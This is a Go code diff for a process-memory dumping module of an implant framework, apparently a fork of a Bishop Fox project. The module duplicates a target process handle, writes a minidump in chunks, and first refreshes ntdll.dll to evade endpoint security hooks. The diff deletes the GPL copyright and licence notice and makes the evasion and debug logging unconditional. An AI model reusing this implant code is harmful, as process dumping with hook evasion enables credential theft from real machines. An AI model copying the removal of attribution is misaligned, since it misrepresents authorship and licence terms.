@@ -1,37 +1,14 @@
 package procdump
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"fmt"
 	"sort"
 	"sync"
 
-	//{{if .Config.Debug}}
 	"log"
-	//{{end}}
 
-	// {{if .Config.Evasion}}
-	// {{if eq .Config.GOARCH "amd64"}}
 	"github.com/cryptdefender3232/phantom/implant/phantom/evasion"
-	// {{end}}
-	// {{end}}
 
 	"bytes"
 	"encoding/binary"
@@ -90,18 +67,14 @@ func (o *outDump) reassemble() []byte {
 	lastChunckOffset := keys[len(keys)-1]
 	lastChunk, ok := o.chunks.Load(lastChunckOffset)
 	if !ok {
-		// {{if .Config.Debug}}
 		log.Println("lastChunk not found")
-		// {{end}}
 		return nil
 	}
 	output := make([]byte, lastChunckOffset+uint64(len(lastChunk.([]byte))))
 	for _, k := range keys {
 		chunk, ok := o.chunks.Load(k)
 		if !ok {
-			// {{if .Config.Debug}}
 			log.Printf("chunk %d not found\n", k)
-			// {{end}}
 			return nil
 		}
 		copy(output[k:], chunk.([]byte))
@@ -124,9 +97,7 @@ func dumpProcess(pid int32) (ProcessDump, error) {
 	currentProcHandle := windows.CurrentProcess()
 	err = windows.DuplicateHandle(hProc, currentProcHandle, currentProcHandle, &lpTargetHandle, 0, false, syscalls.DUPLICATE_SAME_ACCESS)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Println("DuplicateHandle failed")
-		// {{end}}
 		return res, err
 	}
 
@@ -139,18 +110,11 @@ func dumpProcess(pid int32) (ProcessDump, error) {
 func minidump(pid uint32, proc windows.Handle) (ProcessDump, error) {
 	var err error
 	dump := &WindowsDump{}
-	// {{if eq .Config.GOARCH "amd64"}}
-	// Hotfix for #66 - need to dig deeper
-	// {{if .Config.Evasion}}
 	err = evasion.RefreshPE(`c:\windows\system32\ntdll.dll`)
 	if err != nil {
-		//{{if .Config.Debug}}
 		log.Println("RefreshPE failed:", err)
-		//{{end}}
 		return dump, err
 	}
-	// {{end}}
-	// {{end}}
 
 	outData := outDump{
 		chunks: sync.Map{},
@@ -174,13 +138,9 @@ func minidump(pid uint32, proc windows.Handle) (ProcessDump, error) {
 	if err != nil {
 		return dump, err
 	}
-	// {{if .Config.Debug}}
 	log.Println("Dump completed, reassembling...")
-	// {{end}}
 	dump.data = outData.reassemble()
-	// {{if .Config.Debug}}
 	log.Println("Reassembly done!")
-	// {{end}}
 	return dump, nil
 }
 
@@ -254,14 +214,10 @@ func getCallbackInput(callbackInputPtr uintptr) (*MiniDumpCallbackInput, error) 
 func minidumpCallback(callbackParam uintptr, callbackInputPtr uintptr, callbackOutput *MiniDumpCallbackOutput) uintptr {
 	callbackInput, err := getCallbackInput(callbackInputPtr)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("getCallbackInput failed: %s\n", err.Error())
-		// {{end}}
 		return FALSE
 	}
-	// {{if .Config.Debug}}
 	log.Printf("minidumpCallback called: %v\n", callbackInput.CallbackType)
-	// {{end}}
 	switch callbackInput.CallbackType {
 	case IoStartCallback:
 		callbackOutput.Status = S_FALSE
